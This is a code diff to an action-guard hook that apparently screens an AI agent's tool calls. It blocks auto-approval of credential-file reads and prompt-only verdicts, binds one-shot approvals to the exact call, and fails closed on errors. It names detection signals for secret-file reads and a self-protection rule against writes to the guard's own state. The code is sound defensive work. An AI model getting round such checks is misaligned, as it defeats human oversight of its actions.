+    const onlySignals = promptOnlySignals(guard);
+    const promptOnly = Array.isArray(verdict.signals) && verdict.signals.some((s) => onlySignals.includes(s));
+    // read-secret-file (Option B): a read-origin credential card is likewise
+    // released only by a human answer: no `autoApprove` entry (any substring,
+    // any case, '') and no broker pre-clear. Shell, Write and Edit
+    // `touch-sensitive-path` verdicts carry no marker and are unchanged.
+    const readOrigin = isReadOriginVerdict(guard, verdict);
 
     // require_approval — the dangerous tier.
     // Per-operator autoApprove allowlist (family / action / signal match, same
     // matching as the plugin). Never applies to catastrophic — that returned
     // above — nor (#509 r5) to the self-protection floor: no standing
-    // allowlist entry may approve a write to the guard's own state.
+    // allowlist entry may approve a write to the guard's own state; nor
+    // (#1005) to a prompt-only verdict.
     const autoApprove = cfg.autoApprove ?? [];
-    if (autoApprove.length > 0 && !unscannedBlock && !alwaysBlock) {
+    if (autoApprove.length > 0 && !unscannedBlock && !alwaysBlock && !promptOnly && !readOrigin) {
       const hay = [verdict.family, verdict.action, ...verdict.signals].map((s) => String(s).toLowerCase());
       const matched = autoApprove.some((a) => {
         const n = a.toLowerCase();
@@ -4236,9 +4487,25 @@ process.stdin.on('end', async () => {
     // exactly this call; the approval is spent here. Everything else falls
     // through to the normal refusal, which now carries the hash to approve.
     const approvals = await loadApprovals();
-    if (approvals && !alwaysBlock) {
+    // read-secret-file (Option B): a read-origin card is approved for the
+    // EXACT call (no whitespace collapse) plus this session's cwd, for every
+    // path spelling. Every other verdict keeps the tolerant #118 hash. A
+    // marked card that cannot be bound that way (no helper, a throw, no
+    // non-empty cwd from the host) is never given a one-shot at all:
+    // no spend, no pending record, no approve line. The prompt still asks.
+    let readApprovalHash;
+    if (readOrigin && approvals && typeof approvals.readApprovalHash === 'function') {
       try {
-        const spent = approvals.consumeApproval(toolName, toolInput);
+        const h = approvals.readApprovalHash(toolName, toolInput, typeof hookData.cwd === 'string' ? hookData.cwd : undefined);
+        if (typeof h === 'string' && /^[0-9a-f]{64}$/.test(h)) readApprovalHash = h;
+      } catch {
+        readApprovalHash = undefined;
+      }
+    }
+    const oneShotUsable = !readOrigin || readApprovalHash !== undefined;
+    if (approvals && oneShotUsable && !alwaysBlock) {
+      try {
+        const spent = approvals.consumeApproval(toolName, toolInput, readOrigin ? { hash: readApprovalHash } : {});
         if (spent) {
           writeAuditEntry(safeToolName(toolName), safeAllowAuditVerdict(verdict, 'approved'), redactedAuditArgs(toolName, toolInput), 'require_approval', 'approved', baseExtra);
           console.error(
@@ -4271,7 +4538,13 @@ process.stdin.on('end', async () => {
         const spentRetry = retryPlane.mod.consumeRetryGrant(
           {
             hash: retryPlane.mod.hashToolCall(toolName, toolInput),
-            origin: { cwd: retryOriginCwd, tool: toolName },
+            // #1214: the SAME projection the denial row was recorded with
+            // (and that `approve --denial` copied into the grant). Comparing
+            // the raw name here meant a grant for any tool outside
+            // SAFE_TOOL_NAMES, every mcp__* tool among them, was never spent.
+            // The raw name is still bound: `hash` above covers it, so a
+            // different tool never finds this row.
+            origin: { cwd: retryOriginCwd, tool: safeToolName(toolName) },
             // #815 B: a one-tap grant is spent only by this exact call, and
             // only while the guard's verdict on it is still one a tap may
             // answer. A verdict the guard reached no scanned conclusion about
@@ -4330,8 +4603,10 @@ process.stdin.on('end', async () => {
     }
 
     // #509 r5: the broker cannot pre-clear the self-protection floor either;
-    // only a human answer releases a write to the guard's own state.
-    if (brokered?.outcome === 'pre_clear' && !unscannedBlock && !alwaysBlock) {
+    // only a human answer releases a write to the guard's own state. Nor
+    // (#1005) a prompt-only verdict: it falls through to the prompt as a hold.
+    // #853: nor an always-block verdict (`alwaysBlock` includes `selfProtected`).
+    if (brokered?.outcome === 'pre_clear' && !unscannedBlock && !alwaysBlock && !promptOnly && !readOrigin) {
       const brokerAudit = safeBrokerAudit(brokered.audit);
       writeAuditEntry(safeToolName(toolName), safeAllowAuditVerdict(verdict, 'approved'), redactedAuditArgs(toolName, toolInput), 'require_approval', 'approved', { ...baseExtra, ...(brokerAudit ? { broker: brokerAudit } : {}) });
       console.error(`[shieldcortex] approval broker PRE-CLEARED ${safeToolName(toolName)}: ${safeDiagnosticReason(brokered.reason)} [${safeSignalList(verdict.signals).join(', ')}]`);
@@ -4349,13 +4624,14 @@ process.stdin.on('end', async () => {
     // #509: the pending record mints this attempt's reach correlation id; the
     // request row below carries it and the human's answer binds to it.
     let reachAttemptId;
-    if (approvals && !noPromptSurfaceForHold && !alwaysBlock) {
+    if (approvals && !noPromptSurfaceForHold && oneShotUsable && !alwaysBlock) {
       try {
         const pending = approvals.recordPending({
           tool: toolName,
           input: toolInput,
           summary: describeToolCall(toolName, toolInput),
           signals: verdict.signals,
+          ...(readOrigin ? { hash: readApprovalHash } : {}),
         });
         reachAttemptId = typeof pending?.reachAttemptId === 'string' ? pending.reachAttemptId : undefined;
       } catch {
@@ -4373,8 +4649,9 @@ process.stdin.on('end', async () => {
     if (approvals && !noPromptSurfaceForHold && !alwaysBlock) {
       let fullHash;
       try {
-        fullHash = approvals.hashToolCall(toolName, toolInput);
-        message += ` — to allow this exact command once, run in YOUR terminal: shieldcortex approve ${fullHash.slice(0, 12)}`;
+        // An unbindable read-origin card has no hash: no approve line, no ping.
+        fullHash = readOrigin ? readApprovalHash : approvals.hashToolCall(toolName, toolInput);
+        if (fullHash) message += ` — to allow this exact command once, run in YOUR terminal: shieldcortex approve ${fullHash.slice(0, 12)}`;
       } catch {
         // Hash is a nicety; never let it break the refusal path.
       }
@@ -4480,6 +4757,16 @@ process.stdin.on('end', async () => {
     process.exit(0);
   } catch (error) {
     console.error(`[shieldcortex] action-guard hook error: ${error?.message ?? error}`);
+    // Fail closed: an enabled guard that errored before deciding denies; a
+    // decision already on stdout stands. Before the config said enabled, the
+    // old answer (no verdict).
+    if (guardEnabled && !decisionEmitted) {
+      try {
+        emitDecision('deny', 'ShieldCortex Action Guard could not evaluate this request (internal error); failing closed');
+      } catch {
+        process.exit(2);
+      }
+    }
     process.exit(0);
   }
 });
